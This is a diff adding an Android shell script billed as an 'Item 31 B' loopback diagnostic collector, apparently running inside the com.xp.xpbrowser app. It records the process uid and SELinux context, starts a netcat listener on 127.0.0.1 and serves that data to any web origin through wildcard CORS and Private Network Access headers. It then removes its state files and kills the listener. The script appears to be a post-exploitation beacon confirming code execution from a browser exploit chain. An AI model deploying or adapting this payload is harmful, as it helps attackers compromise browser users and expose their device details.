@@ -1,0 +1,179 @@
+#!/system/bin/sh
+# Item 31 B minimal loopback diagnostic collector (unpublished candidate).
+#
+# The first side effect is the listener on 127.0.0.1:39087. A minimal state
+# file is updated before each following step. Responses are:
+#   OPTIONS  -> 200 with CORS and Private Network Access headers
+#   GET      -> 202 b31-minimal-v1-progress while not ready
+#   GET      -> 200 b31-minimal-v1 terminal JSON once ready
+# There is no directory creation, no retrieval, no package action, no helper
+# payload, and no child worker. Only the local listener is used.
+
+T=/system/bin/toybox
+PORT=39087
+LIFETIME=90
+PROTOCOL="b31-minimal-v1"
+PROGRESS_PROTOCOL="b31-minimal-v1-progress"
+APP="/data/data/com.xp.xpbrowser"
+SD="/sdcard/Download"
+
+START_S=$(date +%s 2>/dev/null)
+case "$START_S" in ''|*[!0-9]*) START_S=0 ;; esac
+START_MS="${START_S}000"
+RUN_TOKEN="$$-${START_S}-b31"
+
+UID_NOW=$("$T" id -u 2>/dev/null)
+case "$UID_NOW" in ''|*[!0-9]*) UID_NOW="1000" ;; esac
+CTX_NOW=$("$T" cat /proc/self/attr/current 2>/dev/null | "$T" tr -d '\r\n')
+case "$CTX_NOW" in ''|*[!A-Za-z0-9_:.,-]*) CTX_NOW="unknown" ;; esac
+[ -n "$CTX_NOW" ] || CTX_NOW="unknown"
+
+# The listener command is built in memory and keeps no state of its own.
+SERVER_CMD='
+t=/system/bin/toybox
+IFS= read -r REQ
+H="Access-Control-Allow-Origin: *\r\nAccess-Control-Allow-Private-Network: true\r\nAccess-Control-Allow-Methods: GET, OPTIONS\r\nAccess-Control-Allow-Headers: *\r\nCache-Control: no-store\r\n"
+if [ "${REQ%% *}" = "OPTIONS" ]; then
+  OB="{\"protocol\":\"b31-minimal-v1-options\",\"ok\":true,\"listener\":true}"
+  OL=$(printf "%s" "$OB" | "$t" wc -c 2>/dev/null | "$t" tr -d " \r\n")
+  printf "HTTP/1.1 200 OK\r\nContent-Type: application/json; charset=utf-8\r\nContent-Length: %s\r\n${H}Connection: close\r\n\r\n%s" "$OL" "$OB"
+  exit 0
+fi
+A=/data/data/com.xp.xpbrowser
+D=/sdcard/Download
+TOKEN=@RUN_TOKEN@
+START=@START_S@
+U=@UID_NOW@
+C=@CTX_NOW@
+BODY=""
+SERVED=""
+if [ -f "$A/.b31_ready" ] && [ "$("$t" cat "$A/.b31_ready" 2>/dev/null | "$t" tr -d " \r\n")" = "$TOKEN" ] && [ -f "$A/.b31_terminal" ]; then
+  BODY="$A/.b31_terminal"
+  SERVED="$A/.b31_served"
+elif [ -f "$D/.b31_ready" ] && [ "$("$t" cat "$D/.b31_ready" 2>/dev/null | "$t" tr -d " \r\n")" = "$TOKEN" ] && [ -f "$D/.b31_terminal" ]; then
+  BODY="$D/.b31_terminal"
+  SERVED="$D/.b31_served"
+fi
+if [ -n "$BODY" ]; then
+  L=$("$t" wc -c < "$BODY" 2>/dev/null | "$t" tr -d " \r\n")
+  printf "HTTP/1.1 200 OK\r\nContent-Type: application/json; charset=utf-8\r\nContent-Length: %s\r\n${H}Connection: close\r\n\r\n" "$L"
+  "$t" cat "$BODY" 2>/dev/null
+  STMP="$SERVED.$$"
+  printf "%s" "$TOKEN" > "$STMP" 2>/dev/null && "$t" mv "$STMP" "$SERVED" 2>/dev/null || true
+  exit 0
+fi
+S=""
+for F in "$A/.b31_state" "$D/.b31_state"; do
+  V=$("$t" cat "$F" 2>/dev/null | "$t" tr -d "\r\n")
+  case "$V" in
+    *"\"run_token\":\"$TOKEN\""*) S="$F"; break ;;
+  esac
+done
+if [ -n "$S" ]; then
+  L=$("$t" wc -c < "$S" 2>/dev/null | "$t" tr -d " \r\n")
+  printf "HTTP/1.1 202 Accepted\r\nContent-Type: application/json; charset=utf-8\r\nContent-Length: %s\r\n${H}Connection: close\r\n\r\n" "$L"
+  "$t" cat "$S" 2>/dev/null
+  exit 0
+fi
+FB="{\"protocol\":\"b31-minimal-v1-progress\",\"ok\":true,\"terminal\":false,\"listener\":true,\"stage\":\"b31-collector\",\"step\":\"listener_start\",\"uid\":\"$U\",\"context\":\"$C\",\"run_token\":\"$TOKEN\",\"collected_at_ms\":${START}000,\"steps\":[\"listener_start\"]}"
+FL=$(printf "%s" "$FB" | "$t" wc -c 2>/dev/null | "$t" tr -d " \r\n")
+printf "HTTP/1.1 202 Accepted\r\nContent-Type: application/json; charset=utf-8\r\nContent-Length: %s\r\n${H}Connection: close\r\n\r\n%s" "$FL" "$FB"'
+
+SERVER_CMD=${SERVER_CMD//@RUN_TOKEN@/$RUN_TOKEN}
+SERVER_CMD=${SERVER_CMD//@START_S@/$START_S}
+SERVER_CMD=${SERVER_CMD//@UID_NOW@/$UID_NOW}
+SERVER_CMD=${SERVER_CMD//@CTX_NOW@/$CTX_NOW}
+
+write_state() {
+  STEP=$1
+  case "$STEP" in
+    state_verify) STEPS='["listener_start","state_select","state_verify"]' ;;
+    terminal_write) STEPS='["listener_start","state_select","state_verify","terminal_write"]' ;;
+    ready_publish) STEPS='["listener_start","state_select","state_verify","terminal_write","ready_publish"]' ;;
+    *) return 1 ;;
+  esac
+  SBODY="{\"protocol\":\"b31-minimal-v1-progress\",\"ok\":true,\"terminal\":false,\"listener\":true,\"stage\":\"b31-collector\",\"step\":\"$STEP\",\"uid\":\"$UID_NOW\",\"context\":\"$CTX_NOW\",\"run_token\":\"$RUN_TOKEN\",\"collected_at_ms\":$START_MS,\"steps\":$STEPS}"
+  STMP="$STATE_DIR/.b31_state.$$"
+  if printf "%s" "$SBODY" > "$STMP" 2>/dev/null && "$T" mv "$STMP" "$STATE_DIR/.b31_state" 2>/dev/null; then
+    return 0
+  fi
+  "$T" rm -f "$STMP" 2>/dev/null || true
+  return 1
+}
+
+# Ensure a stale listener from an earlier run cannot silently occupy the port.
+"$T" pkill -TERM -f "nc -s 127.0.0.1 -p $PORT" 2>/dev/null || true
+"$T" sleep 0.3 2>/dev/null || true
+
+# B31_LISTENER_START: the only pre-state side effect.
+( "$T" timeout "$LIFETIME" "$T" nc -s 127.0.0.1 -p "$PORT" -L /system/bin/sh -c "$SERVER_CMD" </dev/null >/dev/null 2>&1 & )
+"$T" sleep 0.25 2>/dev/null || true
+
+# B31_POST_LISTENER_BEGIN
+for D in "$APP" "$SD"; do
+  "$T" rm -f "$D/.b31_state" "$D/.b31_state."*".tmp" "$D/.b31_terminal" "$D/.b31_terminal."*".tmp" \
+    "$D/.b31_ready" "$D/.b31_ready."*".tmp" "$D/.b31_served" "$D/.b31_served."*".tmp" 2>/dev/null || true
+done
+
+STATE_DIR=""
+for D in "$APP" "$SD"; do
+  PTMP="$D/.b31_state.$$"
+  PBODY="{\"protocol\":\"b31-minimal-v1-progress\",\"ok\":true,\"terminal\":false,\"listener\":true,\"stage\":\"b31-collector\",\"step\":\"state_select\",\"uid\":\"$UID_NOW\",\"context\":\"$CTX_NOW\",\"run_token\":\"$RUN_TOKEN\",\"collected_at_ms\":$START_MS,\"steps\":[\"listener_start\",\"state_select\"]}"
+  if { printf "%s" "$PBODY" > "$PTMP"; } 2>/dev/null && "$T" mv "$PTMP" "$D/.b31_state" 2>/dev/null; then
+    STATE_DIR="$D"
+    break
+  fi
+  "$T" rm -f "$PTMP" 2>/dev/null || true
+done
+[ -n "$STATE_DIR" ] || exit 0
+
+# Update the state before every following operation.
+write_state "state_verify" || exit 0
+V=$("$T" cat "$STATE_DIR/.b31_state" 2>/dev/null | "$T" tr -d "\r\n")
+case "$V" in
+  *"\"run_token\":\"$RUN_TOKEN\""*) : ;;
+  *) exit 0 ;;
+esac
+
+write_state "terminal_write" || exit 0
+NOW_S=$("$T" date +%s 2>/dev/null)
+case "$NOW_S" in ''|*[!0-9]*) NOW_S="$START_S" ;; esac
+COLLECTED_MS="${NOW_S}000"
+TERMINAL_BODY="{\"protocol\":\"b31-minimal-v1\",\"ok\":true,\"terminal\":true,\"listener\":true,\"stage\":\"b31-collector\",\"step\":\"terminal_ready\",\"uid\":\"$UID_NOW\",\"context\":\"$CTX_NOW\",\"run_token\":\"$RUN_TOKEN\",\"state_dir\":\"$STATE_DIR\",\"collected_at_ms\":$COLLECTED_MS,\"steps\":[\"listener_start\",\"state_select\",\"state_verify\",\"terminal_write\",\"ready_publish\",\"terminal_ready\"]}"
+TTMP="$STATE_DIR/.b31_terminal.$$"
+if ! { printf "%s" "$TERMINAL_BODY" > "$TTMP" 2>/dev/null && "$T" mv "$TTMP" "$STATE_DIR/.b31_terminal" 2>/dev/null; }; then
+  "$T" rm -f "$TTMP" 2>/dev/null || true
+  exit 0
+fi
+
+write_state "ready_publish" || exit 0
+RTMP="$STATE_DIR/.b31_ready.$$"
+if ! { printf "%s" "$RUN_TOKEN" > "$RTMP" 2>/dev/null && "$T" mv "$RTMP" "$STATE_DIR/.b31_ready" 2>/dev/null; }; then
+  "$T" rm -f "$RTMP" 2>/dev/null || true
+  exit 0
+fi
+
+# Stop the local listener and remove state after the terminal body was served.
+(
+  SEEN=0
+  N=0
+  while [ "$SEEN" -eq 0 ] && [ "$N" -lt 300 ]; do
+    for F in "$APP/.b31_served" "$SD/.b31_served"; do
+      V=$("$T" cat "$F" 2>/dev/null | "$T" tr -d ' \r\n')
+      if [ "$V" = "$RUN_TOKEN" ]; then
+        SEEN=1
+        break
+      fi
+    done
+    [ "$SEEN" -eq 1 ] && break
+    "$T" sleep 0.1
+    N=$((N + 1))
+  done
+  "$T" sleep 2 2>/dev/null || true
+  "$T" pkill -TERM -f "nc -s 127.0.0.1 -p $PORT" 2>/dev/null || true
+  for D in "$APP" "$SD"; do
+    "$T" rm -f "$D/.b31_state" "$D/.b31_state."*".tmp" "$D/.b31_terminal" "$D/.b31_terminal."*".tmp" \
+      "$D/.b31_ready" "$D/.b31_ready."*".tmp" "$D/.b31_served" "$D/.b31_served."*".tmp" 2>/dev/null || true
+  done
+) </dev/null >/dev/null 2>&1 &
+exit 0
